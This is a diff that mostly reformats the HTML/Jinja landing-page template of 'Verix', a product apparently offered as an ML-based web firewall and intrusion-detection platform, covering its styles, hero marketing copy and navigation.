@@ -1,14 +1,20 @@
 <!DOCTYPE html>
 <html lang="{{ lang or 'id' }}">
+
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Verix — {{ tr('Platform Pertahanan Siber & WAF Berbasis Machine Learning', 'Machine Learning Cyber Defense & WAF Platform') }}</title>
-  <meta name="description" content="{{ tr('Verix melindungi sistem web secara real-time dengan Reverse Proxy WAF Gateway, Multi-Tier XGBoost NIDS, AI Security Copilot, dan mitigasi 1-klik Telegram.', 'Verix protects web systems in real time with a Reverse Proxy WAF Gateway, Multi-Tier XGBoost NIDS, AI Security Copilot, and 1-click Telegram mitigation.') }}">
-  <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 40 40'><rect width='40' height='40' rx='10' fill='%23ffffff' stroke='%23C2D6CE' stroke-width='1.5'/><path d='M9.5 11.5h6.5l5.4 16.5h-5.8L9.5 11.5z' fill='%23064E3B'/><path d='M30.5 11.5h-6.1l-4.2 12.2 2.9 4.3 7.4-16.5z' fill='%23047857'/><path d='M24.4 11.5h6.1l-2.3 5.2h-5.6l1.8-5.2z' fill='%2334D399'/></svg>">
+  <title>Verix - {{ tr('Platform Pertahanan Siber & WAF Berbasis Machine Learning', 'Machine Learning Cyber Defense &
+    WAF Platform') }}</title>
+  <meta name="description"
+    content="{{ tr('Verix melindungi sistem web secara real-time dengan Reverse Proxy WAF Gateway, Multi-Tier XGBoost NIDS, AI Security Copilot, dan mitigasi 1-klik Telegram.', 'Verix protects web systems in real time with a Reverse Proxy WAF Gateway, Multi-Tier XGBoost NIDS, AI Security Copilot, and 1-click Telegram mitigation.') }}">
+  <link rel="icon"
+    href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 40 40'><rect width='40' height='40' rx='10' fill='%23ffffff' stroke='%23C2D6CE' stroke-width='1.5'/><path d='M9.5 11.5h6.5l5.4 16.5h-5.8L9.5 11.5z' fill='%23064E3B'/><path d='M30.5 11.5h-6.1l-4.2 12.2 2.9 4.3 7.4-16.5z' fill='%23047857'/><path d='M24.4 11.5h6.1l-2.3 5.2h-5.6l1.8-5.2z' fill='%2334D399'/></svg>">
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@500;600;700&display=swap" rel="stylesheet">
+  <link
+    href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@500;600;700&display=swap"
+    rel="stylesheet">
   <style>
     :root {
       --bg-light: #F3F7F5;
@@ -28,8 +34,19 @@
       --hero-dark: #06110E;
       --hero-card: rgba(8, 22, 18, 0.78);
     }
-    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
-    html { scroll-behavior: smooth; }
+
+    *,
+    *::before,
+    *::after {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    html {
+      scroll-behavior: smooth;
+    }
+
     body {
       font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
       background: var(--bg-light);
@@ -37,9 +54,22 @@
       -webkit-font-smoothing: antialiased;
       overflow-x: hidden;
     }
-    h1, h2, h3, .font-display { font-family: 'Space Grotesk', 'Inter', sans-serif; }
-    .mono { font-family: 'JetBrains Mono', monospace; }
-    a { text-decoration: none; color: inherit; }
+
+    h1,
+    h2,
+    h3,
+    .font-display {
+      font-family: 'Space Grotesk', 'Inter', sans-serif;
+    }
+
+    .mono {
+      font-family: 'JetBrains Mono', monospace;
+    }
+
+    a {
+      text-decoration: none;
+      color: inherit;
+    }
 
     /* ── HERO SECTION (Stitch Dark Forest Emerald) ── */
     .hero-wrap {
@@ -49,6 +79,7 @@
       overflow: hidden;
       border-bottom: 1px solid rgba(52, 211, 153, 0.16);
     }
+
     .hero-bg-img {
       position: absolute;
       inset: 0;
@@ -59,6 +90,7 @@
       opacity: 0.78;
       pointer-events: none;
     }
+
     .hero-scrim {
       position: absolute;
       inset: 0;
@@ -67,6 +99,7 @@
         linear-gradient(180deg, rgba(6, 17, 14, 0.45) 0%, rgba(6, 17, 14, 0.1) 45%, rgba(6, 17, 14, 0.96) 100%);
       pointer-events: none;
     }
+
     .container {
       width: 100%;
       max-width: 1200px;
@@ -84,6 +117,7 @@
       padding: 20px 0;
       gap: 16px;
     }
+
     .nav-links {
       display: flex;
       align-items: center;
@@ -92,7 +126,11 @@
       font-weight: 500;
       color: #C7DDD4;
     }
-    .nav-links a:hover { color: #FFFFFF; }
+
+    .nav-links a:hover {
+      color: #FFFFFF;
+    }
+
     .brand-lockup {
       display: inline-flex;
       align-items: center;
@@ -102,11 +140,13 @@
       font-size: 20px;
       letter-spacing: -0.03em;
     }
+
     .nav-actions {
       display: flex;
       align-items: center;
       gap: 10px;
     }
+
     .lang-pill {
       display: inline-flex;
       align-items: center;
@@ -116,6 +156,7 @@
       padding: 3px;
       backdrop-filter: blur(8px);
     }
+
     .lang-pill a {
       font-size: 11.5px;
       font-weight: 700;
@@ -124,11 +165,13 @@
       color: #B4CFC4;
       transition: all 0.15s;
     }
+
     .lang-pill a.active {
       background: var(--brand);
       color: #FFFFFF;
       box-shadow: 0 2px 8px rgba(4, 120, 87, 0.45);
     }
+
     .btn {
       display: inline-flex;
       align-items: center;
@@ -142,33 +185,48 @@
       transition: all 0.18s ease;
       border: 1px solid transparent;
     }
+
     .btn-emerald {
       background: var(--brand);
       color: #FFFFFF;
       box-shadow: 0 8px 24px rgba(4, 120, 87, 0.35);
     }
+
     .btn-emerald:hover {
       background: var(--brand-hover);
       transform: translateY(-1px);
     }
+
     .btn-ghost-dark {
       background: rgba(255, 255, 255, 0.08);
       border-color: rgba(167, 243, 208, 0.25);
       color: #ECFDF5;
     }
-    .btn-ghost-dark:hover { background: rgba(255, 255, 255, 0.15); }
+
+    .btn-ghost-dark:hover {
+      background: rgba(255, 255, 255, 0.15);
+    }
+
     .btn-white {
       background: #FFFFFF;
       color: var(--text);
       border-color: #FFFFFF;
     }
-    .btn-white:hover { background: #ECFDF5; }
+
+    .btn-white:hover {
+      background: #ECFDF5;
+    }
+
     .btn-outline-light {
       background: #FFFFFF;
       color: var(--text);
       border-color: var(--border-strong);
     }
-    .btn-outline-light:hover { border-color: var(--brand); color: var(--brand); }
+
+    .btn-outline-light:hover {
+      border-color: var(--brand);
+      color: var(--brand);
+    }
 
     /* Hero Main */
     .hero-main {
@@ -178,12 +236,14 @@
       align-items: center;
       padding: 36px 0 42px;
     }
+
     .pill-row {
       display: flex;
       flex-wrap: wrap;
       gap: 8px;
       margin-bottom: 20px;
     }
+
     .hero-pill {
       font-size: 11.5px;
       font-weight: 600;
@@ -194,6 +254,7 @@
       padding: 5px 12px;
       backdrop-filter: blur(8px);
     }
+
     .hero-title {
       font-size: clamp(36px, 5vw, 56px);
       font-weight: 700;
@@ -203,7 +264,11 @@
       margin-bottom: 18px;
       max-width: 620px;
     }
-    .hero-title span { color: var(--brand-mint); }
+
+    .hero-title span {
+      color: var(--brand-mint);
+    }
+
     .hero-sub {
       font-size: 15.5px;
       line-height: 1.65;
@@ -211,12 +276,14 @@
       max-width: 540px;
       margin-bottom: 26px;
     }
+
     .hero-cta-row {
       display: flex;
       flex-wrap: wrap;
       align-items: center;
       gap: 14px;
     }
+
     .hero-stat-inline {
       display: flex;
       gap: 24px;
@@ -224,16 +291,19 @@
       padding-left: 20px;
       border-left: 1px solid rgba(167, 243, 208, 0.22);
     }
+
     .hero-stat-inline strong {
       display: block;
       font-family: 'Space Grotesk', sans-serif;
       font-size: 20px;
       color: #FFFFFF;
     }
+
     .hero-stat-inline span {
       font-size: 11.5px;
       color: #9BB8AC;
     }
+
     .hero-float-card {
       justify-self: end;
       width: 100%;
@@ -245,6 +315,7 @@
       backdrop-filter: blur(14px);
       box-shadow: 0 20px 50px rgba(0, 0, 0, 0.35);
     }
+
     .hero-float-top {
       display: flex;
       align-items: center;
@@ -253,6 +324,7 @@
       color: #9BB8AC;
       margin-bottom: 10px;
     }
+
     .hero-float-top strong {
       font-family: 'JetBrains Mono', monospace;
       font-size: 14px;
@@ -266,6 +338,7 @@
       gap: 18px;
       padding-bottom: 52px;
     }
+
     .bento-card {
       background: var(--hero-card);
       border: 1px solid rgba(167, 243, 208, 0.18);
@@ -280,14 +353,17 @@
       overflow: hidden;
       transition: border-color 0.2s, transform 0.2s;
     }
+
     .bento-card:hover {
       border-color: rgba(52, 211, 153, 0.48);
       transform: translateY(-2px);
     }
+
     .bento-orb-card {
       padding: 0;
       background: #071713;
     }
+
     .bento-orb-card img {
       position: absolute;
       inset: 0;
@@ -297,7 +373,11 @@
       opacity: 0.92;
       transition: transform 0.5s ease;
     }
-    .bento-orb-card:hover img { transform: scale(1.04); }
+
+    .bento-orb-card:hover img {
+      transform: scale(1.04);
+    }
+
     .bento-orb-overlay {
       position: relative;
       z-index: 2;
@@ -308,6 +388,7 @@
       justify-content: space-between;
       background: linear-gradient(180deg, rgba(6, 17, 14, 0.15) 0%, rgba(6, 17, 14, 0.85) 100%);
     }
+
     .bento-badge {
       display: inline-flex;
       align-items: center;
@@ -321,18 +402,30 @@
       padding: 4px 10px;
       width: fit-content;
     }
+
     .pulse-dot {
       animation: pulseGlow 2.2s ease-in-out infinite;
     }
+
     @keyframes pulseGlow {
-      0%, 100% { opacity: 1; transform: scale(1); }
-      50% { opacity: 0.55; transform: scale(1.25); }
+
+      0%,
+      100% {
+        opacity: 1;
+        transform: scale(1);
+      }
+
+      50% {
+        opacity: 0.55;
+        transform: scale(1.25);
+      }
     }
 
     /* ── LIGHT SECTIONS ── */
     section.light-sec {
       padding: 80px 0;
     }
+
     .sec-eyebrow {
       display: inline-flex;
       align-items: center;
@@ -348,6 +441,7 @@
       border-radius: 999px;
       margin-bottom: 14px;
     }
+
     .sec-title {
       font-size: clamp(28px, 3.6vw, 40px);
       font-weight: 700;
@@ -355,7 +449,11 @@
       line-height: 1.15;
       color: var(--text);
     }
-    .sec-title span { color: var(--brand); }
+
+    .sec-title span {
+      color: var(--brand);
+    }
+
     .sec-desc {
       font-size: 15px;
       color: var(--text-muted);
@@ -371,12 +469,14 @@
       align-items: end;
       margin-bottom: 40px;
     }
+
     .about-grid {
       display: grid;
       grid-template-columns: 0.95fr 1.05fr;
       gap: 28px;
       align-items: stretch;
     }
+
     .about-visual {
       background: linear-gradient(145deg, #061914 0%, #064E3B 100%);
       border-radius: 24px;
@@ -389,6 +489,7 @@
       justify-content: space-between;
       min-height: 360px;
     }
+
     .about-visual img {
       position: absolute;
       inset: 0;
@@ -398,12 +499,18 @@
       opacity: 0.36;
       pointer-events: none;
     }
-    .about-visual > * { position: relative; z-index: 2; }
+
+    .about-visual>* {
+      position: relative;
+      z-index: 2;
+    }
+
     .cap-list {
       display: flex;
       flex-direction: column;
       gap: 14px;
     }
+
     .cap-row {
       background: var(--surface);
       border: 1px solid var(--border);
@@ -415,10 +522,12 @@
       align-items: start;
       transition: border-color 0.2s, box-shadow 0.2s;
     }
+
     .cap-row:hover {
       border-color: var(--brand-border);
       box-shadow: 0 8px 24px rgba(4, 120, 87, 0.08);
     }
+
     .cap-ico {
       width: 44px;
       height: 44px;
@@ -430,8 +539,19 @@
       align-items: center;
       justify-content: center;
     }
-    .cap-row h3 { font-size: 16px; font-weight: 700; margin-bottom: 4px; color: var(--text); }
-    .cap-row p { font-size: 13.5px; color: var(--text-muted); line-height: 1.55; }
+
+    .cap-row h3 {
+      font-size: 16px;
+      font-weight: 700;
+      margin-bottom: 4px;
+      color: var(--text);
+    }
+
+    .cap-row p {
+      font-size: 13.5px;
+      color: var(--text-muted);
+      line-height: 1.55;
+    }
 
     .arch-strip {
       display: grid;
@@ -439,12 +559,14 @@
       gap: 14px;
       margin-top: 24px;
     }
+
     .arch-box {
       background: var(--surface);
       border: 1px solid var(--border);
       border-radius: 16px;
       padding: 18px 20px;
     }
+
     .arch-box strong {
       display: block;
       font-family: 'Space Grotesk', sans-serif;
@@ -452,6 +574,7 @@
       color: var(--brand);
       margin-bottom: 4px;
     }
+
     .arch-box span {
       font-size: 12.5px;
       color: var(--text-muted);
@@ -463,12 +586,14 @@
       border-top: 1px solid var(--border);
       border-bottom: 1px solid var(--border);
     }
+
     .atk-tabs {
       display: flex;
       flex-wrap: wrap;
       gap: 8px;
       margin: 26px 0 24px;
     }
+
     .atk-tab {
       display: inline-flex;
       align-items: center;
@@ -483,23 +608,27 @@
       cursor: pointer;
       transition: all 0.16s ease;
     }
+
     .atk-tab .dot {
       width: 9px;
       height: 9px;
       border-radius: 50%;
       flex-shrink: 0;
     }
+
     .atk-tab.active {
       color: #FFFFFF;
       border-color: transparent;
       box-shadow: 0 6px 16px rgba(12, 26, 22, 0.14);
     }
+
     .atk-stage {
       display: grid;
       grid-template-columns: 1.15fr 0.85fr;
       gap: 22px;
       align-items: stretch;
     }
+
     .atk-card {
       background: var(--bg-light);
       border: 1.5px solid var(--border);
@@ -509,12 +638,14 @@
       flex-direction: column;
       justify-content: space-between;
     }
+
     .atk-steps {
       display: flex;
       flex-direction: column;
       gap: 12px;
       margin-top: 20px;
     }
+
     .atk-step {
       background: #FFFFFF;
       border: 1px solid var(--border);
@@ -524,6 +655,7 @@
       gap: 12px;
       align-items: flex-start;
     }
+
     .atk-step-num {
       width: 26px;
       height: 26px;
@@ -536,6 +668,7 @@
       color: #FFFFFF;
       flex-shrink: 0;
     }
+
     .atk-visual-panel {
       border-radius: 22px;
       padding: 26px;
@@ -548,6 +681,7 @@
       position: relative;
       overflow: hidden;
     }
+
     .atk-code-box {
       background: rgba(4, 12, 10, 0.86);
       border: 1px solid rgba(167, 243, 208, 0.2);
@@ -559,6 +693,7 @@
       word-break: break-all;
       margin: 18px 0;
     }
+
     .color-legend {
       margin-top: 24px;
       padding: 18px 20px;
@@ -571,6 +706,7 @@
       gap: 10px 18px;
       font-size: 12.5px;
     }
+
     .legend-chip {
       display: inline-flex;
       align-items: center;
@@ -578,6 +714,7 @@
       font-weight: 600;
       color: var(--text);
     }
+
     .legend-chip i {
       width: 10px;
       height: 10px;
@@ -592,11 +729,13 @@
       gap: 36px;
       align-items: start;
     }
+
     .faq-list {
       display: flex;
       flex-direction: column;
       gap: 12px;
     }
+
     details.faq-item {
       background: #FFFFFF;
       border: 1.5px solid var(--border);
@@ -604,10 +743,12 @@
       transition: border-color 0.18s ease, box-shadow 0.18s ease;
       overflow: hidden;
     }
+
     details.faq-item[open] {
       border-color: var(--brand);
       box-shadow: 0 10px 26px rgba(4, 120, 87, 0.08);
     }
+
     details.faq-item summary {
       list-style: none;
       cursor: pointer;
@@ -621,7 +762,11 @@
       color: var(--text);
       user-select: none;
     }
-    details.faq-item summary::-webkit-details-marker { display: none; }
+
+    details.faq-item summary::-webkit-details-marker {
+      display: none;
+    }
+
     details.faq-item summary .faq-plus {
       width: 28px;
       height: 28px;
@@ -637,12 +782,14 @@
       flex-shrink: 0;
       transition: transform 0.2s ease, background 0.2s ease, color 0.2s ease;
     }
+
     details.faq-item[open] summary .faq-plus {
       transform: rotate(45deg);
       background: var(--brand);
       border-color: var(--brand);
       color: #FFFFFF;
     }
+
     .faq-answer {
       padding: 0 20px 18px;
       font-size: 14px;
@@ -675,6 +822,7 @@
       padding: 56px 0 34px;
       border-top: 1px solid rgba(52, 211, 153, 0.16);
     }
+
     .footer-grid {
       display: grid;
       grid-template-columns: 1.5fr 1fr 1fr 1fr;
@@ -682,6 +830,7 @@
       padding-bottom: 36px;
       border-bottom: 1px solid rgba(167, 243, 208, 0.12);
     }
+
     .footer-col h4 {
       color: #FFFFFF;
       font-size: 13px;
@@ -690,13 +839,18 @@
       letter-spacing: 0.06em;
       margin-bottom: 14px;
     }
+
     .footer-col a {
       display: block;
       font-size: 13.5px;
       color: #9BB8AC;
       margin-bottom: 9px;
     }
-    .footer-col a:hover { color: var(--brand-mint); }
+
+    .footer-col a:hover {
+      color: var(--brand-mint);
+    }
+
     .footer-bottom {
       display: flex;
       flex-wrap: wrap;
@@ -709,31 +863,55 @@
     }
 
     @media (max-width: 960px) {
-      .hero-main, .hero-bento, .about-head, .about-grid, .atk-stage, .faq-grid, .footer-grid {
+
+      .hero-main,
+      .hero-bento,
+      .about-head,
+      .about-grid,
+      .atk-stage,
+      .faq-grid,
+      .footer-grid {
         grid-template-columns: 1fr;
       }
-      .arch-strip { grid-template-columns: repeat(2, 1fr); }
-      .nav-links { display: none; }
-      .hero-float-card { justify-self: start; max-width: 100%; }
-      .hero-stat-inline { margin-left: 0; padding-left: 0; border-left: none; }
+
+      .arch-strip {
+        grid-template-columns: repeat(2, 1fr);
+      }
+
+      .nav-links {
+        display: none;
+      }
+
+      .hero-float-card {
+        justify-self: start;
+        max-width: 100%;
+      }
+
+      .hero-stat-inline {
+        margin-left: 0;
+        padding-left: 0;
+        border-left: none;
+      }
     }
   </style>
 </head>
+
 <body>
 
   <!-- ════════════ HERO (DARK FOREST EMERALD + CYBER GUARDIAN) ════════════ -->
   <header class="hero-wrap" id="beranda">
-    <img class="hero-bg-img" src="{{ url_for('static', filename='img/verix-hero-bg.jpg') }}" alt="Verix Cyber Defense Background" />
+    <img class="hero-bg-img" src="{{ url_for('static', filename='img/verix-hero-bg.jpg') }}"
+      alt="Verix Cyber Defense Background" />
     <div class="hero-scrim"></div>
 
     <div class="container">
       <nav class="navbar">
         <a href="{{ url_for('landing') }}" class="brand-lockup" aria-label="Verix">
           <svg width="34" height="34" viewBox="0 0 40 40" fill="none" xmlns="http://www.w3.org/2000/svg">
-            <rect width="40" height="40" rx="10" fill="#FFFFFF" stroke="rgba(167,243,208,0.45)" stroke-width="1.5"/>
-            <path d="M9.5 11.5H16L21.4 28H15.6L9.5 11.5Z" fill="#064E3B"/>
-            <path d="M30.5 11.5H24.4L20.2 23.7L23.1 28L30.5 11.5Z" fill="#047857"/>
-            <path d="M24.4 11.5H30.5L28.2 16.7H22.6L24.4 11.5Z" fill="#34D399"/>
+            <rect width="40" height="40" rx="10" fill="#FFFFFF" stroke="rgba(167,243,208,0.45)" stroke-width="1.5" />
+            <path d="M9.5 11.5H16L21.4 28H15.6L9.5 11.5Z" fill="#064E3B" />
+            <path d="M30.5 11.5H24.4L20.2 23.7L23.1 28L30.5 11.5Z" fill="#047857" />
+            <path d="M24.4 11.5H30.5L28.2 16.7H22.6L24.4 11.5Z" fill="#34D399" />
           </svg>
           <span><span style="color:#FFFFFF;">Veri</span><span style="color:#34D399;">x</span></span>
         </a>
@@ -752,14 +930,15 @@
             <a href="{{ url_for('set_lang', lang_code='en') }}" class="{{ 'active' if lang == 'en' else '' }}">EN</a>
           </div>
           {% if current_user.is_authenticated %}
-            {% if current_user.is_superadmin %}
-              <a href="{{ url_for('superadmin.overview') }}" class="btn btn-emerald">{{ tr('Console Superadmin', 'Superadmin Console') }} →</a>
-            {% else %}
-              <a href="{{ url_for('index') }}" class="btn btn-emerald">{{ tr('Buka Dashboard', 'Open Dashboard') }} →</a>
-            {% endif %}
+          {% if current_user.is_superadmin %}
+          <a href="{{ url_for('superadmin.overview') }}" class="btn btn-emerald">{{ tr('Console Superadmin', 'Superadmin
+            Console') }} →</a>
           {% else %}
-            <a href="{{ url_for('login') }}" class="btn btn-ghost-dark">{{ tr('Masuk', 'Sign In') }}</a>
-            <a href="{{ url_for('register') }}" class="btn btn-emerald">{{ tr('Daftar Gratis', 'Get Started') }} ↗</a>
+          <a href="{{ url_for('index') }}" class="btn btn-emerald">{{ tr('Buka Dashboard', 'Open Dashboard') }} →</a>
+          {% endif %}
+          {% else %}
+          <a href="{{ url_for('login') }}" class="btn btn-ghost-dark">{{ tr('Masuk', 'Sign In') }}</a>
+          <a href="{{ url_for('register') }}" class="btn btn-emerald">{{ tr('Daftar Gratis', 'Get Started') }} ↗</a>
           {% endif %}
         </div>
       </nav>
@@ -773,13 +952,16 @@
           </div>
 
           <h1 class="hero-title">
-            {{ tr('Lindungi Sistem Web Anda', 'Protect Your Web Systems') }} <span>{{ tr('Tanpa Batas', 'Without Limits') }}</span>
+            {{ tr('Lindungi Sistem Web Anda', 'Protect Your Web Systems') }} <span>{{ tr('Tanpa Batas', 'Without
+              Limits') }}</span>
           </h1>
 
           <p class="hero-sub">
             {{ tr(
-              'Verix menggabungkan Reverse Proxy WAF Gateway, model deteksi Multi-Tier Pure XGBoost (CIC-IDS2017 & Payload L7), AI Security Copilot, dan mitigasi 1-klik Telegram dalam satu panel kendali modern.',
-              'Verix unifies a Reverse Proxy WAF Gateway, Multi-Tier Pure XGBoost detection models (CIC-IDS2017 & L7 Payload), AI Security Copilot, and 1-click Telegram mitigation in one modern control plane.'
+            'Verix menggabungkan Reverse Proxy WAF Gateway, model deteksi Multi-Tier Pure XGBoost (CIC-IDS2017 & Payload
+            L7), AI Security Copilot, dan mitigasi 1-klik Telegram dalam satu panel kendali modern.',
+            'Verix unifies a Reverse Proxy WAF Gateway, Multi-Tier Pure XGBoost detection models (CIC-IDS2017 & L7
+            Payload), AI Security Copilot, and 1-click Telegram mitigation in one modern control plane.'
             ) }}
           </p>
 
@@ -788,13 +970,13 @@
               {{ tr('Pelajari Jenis Serangan', 'Explore Attack Taxonomy') }} ↗
             </a>
             {% if current_user.is_authenticated %}
-              <a href="{{ url_for('index') }}" class="btn btn-ghost-dark" style="padding:12px 22px;">
-                {{ tr('Masuk ke Panel', 'Go to Console') }}
-              </a>
+            <a href="{{ url_for('index') }}" class="btn btn-ghost-dark" style="padding:12px 22px;">
+              {{ tr('Masuk ke Panel', 'Go to Console') }}
+            </a>
             {% else %}
-              <a href="{{ url_for('register') }}" class="btn btn-ghost-dark" style="padding:12px 22px;">
-                {{ tr('Buat Akun Analis', 'Create Analyst Account') }}
-              </a>
+            <a href="{{ url_for('register') }}" class="btn btn-ghost-dark" style="padding:12px 22px;">
+              {{ tr('Buat Akun Analis', 'Create Analyst Account') }}
+            </a>
             {% endif %}
             <div class="hero-stat-inline">
               <div>
@@ -815,9 +997,11 @@
             <strong>WAF ACTIVE</strong>
           </div>
           <div style="font-size:14px;font-weight:600;color:#FFFFFF;line-height:1.45;margin-bottom:12px;">
-            {{ tr('Inspeksi HTTP/HTTPS & Mitigasi Otomatis Berbasis Kebijakan', 'Policy-Driven HTTP/HTTPS Inspection & Automated Mitigation') }}
+            {{ tr('Inspeksi HTTP/HTTPS & Mitigasi Otomatis Berbasis Kebijakan', 'Policy-Driven HTTP/HTTPS Inspection &
+            Automated Mitigation') }}
           </div>
-          <a href="#tentang" style="font-size:12.5px;font-weight:600;color:#34D399;display:inline-flex;align-items:center;gap:6px;">
+          <a href="#tentang"
+            style="font-size:12.5px;font-weight:600;color:#34D399;display:inline-flex;align-items:center;gap:6px;">
             {{ tr('Lihat Arsitektur', 'View Architecture') }} →
           </a>
         </div>
@@ -828,8 +1012,11 @@
         <!-- Bento 1 -->
         <div class="bento-card">
           <div style="display:flex;align-items:center;justify-content:space-between;">
-            <span style="width:40px;height:40px;border-radius:12px;background:rgba(4,120,87,0.4);border:1px solid rgba(52,211,153,0.35);display:flex;align-items:center;justify-content:center;color:#34D399;">
-              <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
+            <span
+              style="width:40px;height:40px;border-radius:12px;background:rgba(4,120,87,0.4);border:1px solid rgba(52,211,153,0.35);display:flex;align-items:center;justify-content:center;color:#34D399;">
+              <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z" />
+              </svg>
             </span>
             <span class="mono" style="font-size:11px;color:#9BB8AC;letter-spacing:0.06em;">WAF-GATEWAY</span>
           </div>
@@ -843,7 +1030,8 @@
               <span class="hero-pill" style="padding:3px 10px;font-size:11px;">Rate Limit L1</span>
             </div>
           </div>
-          <a href="{{ url_for('register') if not current_user.is_authenticated else url_for('index') }}" class="btn btn-white" style="width:100%;justify-content:space-between;padding:10px 16px;">
+          <a href="{{ url_for('register') if not current_user.is_authenticated else url_for('index') }}"
+            class="btn btn-white" style="width:100%;justify-content:space-between;padding:10px 16px;">
             <span>{{ tr('Mulai Proteksi', 'Start Protecting') }}</span>
             <span>↗</span>
           </a>
@@ -858,7 +1046,9 @@
               CORE ML ENGINE
             </span>
             <div>
-              <div style="width:34px;height:34px;border-radius:50%;background:rgba(255,255,255,0.14);border:1px solid rgba(167,243,208,0.35);display:flex;align-items:center;justify-content:center;color:#FFFFFF;margin-bottom:10px;">↗</div>
+              <div
+                style="width:34px;height:34px;border-radius:50%;background:rgba(255,255,255,0.14);border:1px solid rgba(167,243,208,0.35);display:flex;align-items:center;justify-content:center;color:#FFFFFF;margin-bottom:10px;">
+                ↗</div>
               <h3 style="font-size:19px;font-weight:700;color:#FFFFFF;">
                 {{ tr('Optimasi Keamanan Berkelanjutan', 'Continuous Security Optimization') }}
               </h3>
@@ -870,29 +1060,36 @@
         <div class="bento-card">
           <div style="display:flex;align-items:flex-start;justify-content:space-between;">
             <div>
-              <div class="font-display" style="font-size:30px;font-weight:700;color:#FFFFFF;line-height:1;">L1 + L2</div>
-              <div style="font-size:12px;color:#9BB8AC;margin-top:4px;">{{ tr('Inspeksi Dual-Layer Aktif', 'Dual-Layer Active Inspection') }}</div>
+              <div class="font-display" style="font-size:30px;font-weight:700;color:#FFFFFF;line-height:1;">L1 + L2
+              </div>
+              <div style="font-size:12px;color:#9BB8AC;margin-top:4px;">{{ tr('Inspeksi Dual-Layer Aktif', 'Dual-Layer
+                Active Inspection') }}</div>
             </div>
-            <span style="width:34px;height:34px;border-radius:10px;background:rgba(255,255,255,0.06);border:1px solid rgba(167,243,208,0.2);display:flex;align-items:center;justify-content:center;color:#34D399;">
-              <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="22 12 18 12 15 21 9 3 6 12 2 12"/></svg>
+            <span
+              style="width:34px;height:34px;border-radius:10px;background:rgba(255,255,255,0.06);border:1px solid rgba(167,243,208,0.2);display:flex;align-items:center;justify-content:center;color:#34D399;">
+              <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                <polyline points="22 12 18 12 15 21 9 3 6 12 2 12" />
+              </svg>
             </span>
           </div>
 
           <svg viewBox="0 0 280 80" style="width:100%;height:76px;margin:10px 0;" aria-hidden="true">
             <defs>
               <linearGradient id="verixArea" x1="0" y1="0" x2="0" y2="1">
-                <stop offset="0%" stop-color="#34D399" stop-opacity="0.32"/>
-                <stop offset="100%" stop-color="#34D399" stop-opacity="0"/>
+                <stop offset="0%" stop-color="#34D399" stop-opacity="0.32" />
+                <stop offset="100%" stop-color="#34D399" stop-opacity="0" />
               </linearGradient>
             </defs>
-            <path d="M8,64 L62,54 L118,58 L174,30 L226,38 L272,16 L272,76 L8,76 Z" fill="url(#verixArea)"/>
-            <polyline points="8,64 62,54 118,58 174,30 226,38 272,16" fill="none" stroke="#34D399" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"/>
-            <circle cx="174" cy="30" r="4.5" fill="#ECFDF5" stroke="#047857" stroke-width="2" class="pulse-dot"/>
-            <circle cx="272" cy="16" r="4.5" fill="#34D399" class="pulse-dot"/>
+            <path d="M8,64 L62,54 L118,58 L174,30 L226,38 L272,16 L272,76 L8,76 Z" fill="url(#verixArea)" />
+            <polyline points="8,64 62,54 118,58 174,30 226,38 272,16" fill="none" stroke="#34D399" stroke-width="2.5"
+              stroke-linecap="round" stroke-linejoin="round" />
+            <circle cx="174" cy="30" r="4.5" fill="#ECFDF5" stroke="#047857" stroke-width="2" class="pulse-dot" />
+            <circle cx="272" cy="16" r="4.5" fill="#34D399" class="pulse-dot" />
           </svg>
 
           <div style="display:flex;align-items:center;justify-content:space-between;font-size:12px;">
-            <span style="color:#ECFDF5;font-weight:600;">{{ tr('Deteksi & Mitigasi Real-Time', 'Real-Time Threat Detection') }}</span>
+            <span style="color:#ECFDF5;font-weight:600;">{{ tr('Deteksi & Mitigasi Real-Time', 'Real-Time Threat
+              Detection') }}</span>
             <span class="mono" style="color:#34D399;">XGBoost + TF-IDF</span>
           </div>
         </div>
@@ -907,13 +1104,16 @@
         <div>
           <span class="sec-eyebrow">{{ tr('Tentang Platform', 'About Platform') }}</span>
           <h2 class="sec-title">
-            {{ tr('Keamanan Modern untuk', 'Modern Defense for') }} <span>{{ tr('Infrastruktur Web Anda', 'Your Web Infrastructure') }}</span>
+            {{ tr('Keamanan Modern untuk', 'Modern Defense for') }} <span>{{ tr('Infrastruktur Web Anda', 'Your Web
+              Infrastructure') }}</span>
           </h2>
         </div>
         <p class="sec-desc">
           {{ tr(
-            'Dirancang untuk mendeteksi serangan jaringan dan lapisan aplikasi secara akurat tanpa konfigurasi rumit — mulai dari pemblokiran otomatis di Gateway hingga panduan mitigasi berbasis AI.',
-            'Built to detect network and application-layer threats accurately without complex setup — from automated Gateway blocking to AI-assisted mitigation guidance.'
+          'Dirancang untuk mendeteksi serangan jaringan dan lapisan aplikasi secara akurat tanpa konfigurasi rumit -
+          mulai dari pemblokiran otomatis di Gateway hingga panduan mitigasi berbasis AI.',
+          'Built to detect network and application-layer threats accurately without complex setup - from automated
+          Gateway blocking to AI-assisted mitigation guidance.'
           ) }}
         </p>
       </div>
@@ -924,13 +1124,16 @@
           <div>
             <span class="bento-badge">VERIX ARCHITECTURE</span>
